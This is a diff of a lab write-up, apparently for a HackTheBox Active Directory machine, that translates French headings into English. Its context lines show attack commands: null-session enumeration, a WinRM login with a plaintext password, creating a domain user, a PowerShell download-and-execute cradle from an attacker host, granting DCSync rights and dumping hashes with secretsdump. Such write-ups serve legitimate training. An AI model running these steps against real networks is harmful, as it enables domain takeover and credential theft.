@@ -123,7 +123,7 @@ enumdomusers
 
 <figure><img src="../../../.gitbook/assets/image (1567).png" alt=""><figcaption></figcaption></figure>
 
-#### Listons les groupes :
+#### List the groups:
 
 ```bash
 rpcclient -U "" 10.10.10.161 -N -c 'enumdomgroups'
@@ -177,7 +177,7 @@ evil-winrm -i 10.10.10.161 -u 'svc-alfresco' -p 's3rvice'
 
 ## Privilege Escalation:
 
-### List of the Domain with Bloodhound: <a href="#enumeration-du-domaine-avec-bloodhound" id="enumeration-du-domaine-avec-bloodhound"></a>
+### Domain Enumeration with BloodHound <a href="#domain-enumeration-with-bloodhound" id="domain-enumeration-with-bloodhound"></a>
 
 <details>
 
@@ -203,7 +203,7 @@ bloodhound &> /dev/null & disown
 
 <figure><img src="../../../.gitbook/assets/image (1577).png" alt=""><figcaption></figcaption></figure>
 
-### Collecte d'informations avec SharpHound.ps1 : <a href="#collecte-dinformations-avec-sharphound.ps1" id="collecte-dinformations-avec-sharphound.ps1"></a>
+### Collect Information with SharpHound.ps1 <a href="#collect-information-with-sharphound.ps1" id="collect-information-with-sharphound.ps1"></a>
 
 {% embed url="https://github.com/puckiestyle/powershell/blob/master/SharpHound.ps1" %}
 
@@ -257,7 +257,7 @@ net user jordanmacia password123$ /add /domain
 
 <figure><img src="../../../.gitbook/assets/image (2125).png" alt=""><figcaption></figcaption></figure>
 
-### Tentative de DCSync sans droits suffisants.
+### DCSync Attempt without Sufficient Rights
 
 ```bash
 impacket-secretsdump htb.local/jordanmacia@10.10.10.161
@@ -302,13 +302,13 @@ powershell "IEX(New-Object Net.WebClient).downloadString('http://10.10.14.11/Pow
 
 ## Vulnerability DCSync Attack: <a href="#vulnerabilite-dcsync-attack" id="vulnerabilite-dcsync-attack"></a>
 
-#### Run the Add-DomainObjectAcl command to get the hashs.
+#### Run the Add-DomainObjectAcl command to get the hashes.
 
 ```
 Add-DomainObjectAcl -Credential $Cred -TargetIdentity "DC=htb,DC=local" -PrincipalIdentity jordanmacia -Rights DCSync
 ```
 
-#### Using Impacket to extract hashs with the user jordanmacia.
+#### Using Impacket to extract hashes with the user jordanmacia.
 
 ```
 impacket-secretsdump htb.local/jordanmacia@10.10.10.161
